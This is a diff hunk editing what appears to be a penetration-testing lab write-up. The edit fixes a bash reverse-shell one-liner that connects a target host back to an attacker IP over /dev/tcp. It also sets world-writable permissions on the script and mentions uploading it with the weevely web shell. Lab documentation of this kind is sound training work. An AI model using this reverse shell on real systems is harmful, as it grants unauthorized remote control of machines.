@@ -88,8 +88,8 @@ Once the script was executed commands can be from from the kali machine to the R
 
 Next a very similar bash script was uploaded to the pippen target. Below is the script was created and given read,write,and execute permissions for everyone
 ```
-echo "/bin/bash -i >& /dev/tcp/10.0.99.106/4449 -0>&1" > emily.sh
-chmod 777 
+echo "/bin/bash -i >& /dev/tcp/10.0.99.106/4449 0>&1" > emily.sh
+chmod 777 emily.sh
 ```
 Next the script was uploaded with weevely 
 
